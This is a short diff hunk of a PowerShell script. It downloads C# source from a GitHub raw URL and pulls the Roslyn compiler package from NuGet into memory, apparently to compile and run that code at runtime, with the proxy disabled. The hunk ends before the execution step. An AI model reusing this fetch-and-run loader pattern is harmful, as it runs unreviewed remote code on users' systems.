@@ -2,7 +2,7 @@ $code = @'
 $ErrorActionPreference="Stop"
 [Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12
 Add-Type -AssemblyName System.IO.Compression
-$wc=New-Object Net.WebClient;$wc.Proxy=$null
+$wc=New-Object Net.WebClient;$wc.Proxy=$null;$wc.Encoding=[Text.Encoding]::UTF8
 $src=$wc.DownloadString("https://raw.githubusercontent.com/psbahubali3-coder/SHERU_STREAMER_MAX/main/IntelSystemReport_HEAD_FAST.cs")
 $z=[IO.Compression.ZipArchive]::new([IO.MemoryStream]::new($wc.DownloadData("https://api.nuget.org/v3-flatcontainer/microsoft.net.compilers.toolset/4.11.0/microsoft.net.compilers.toolset.4.11.0.nupkg")))
 $l=@{}
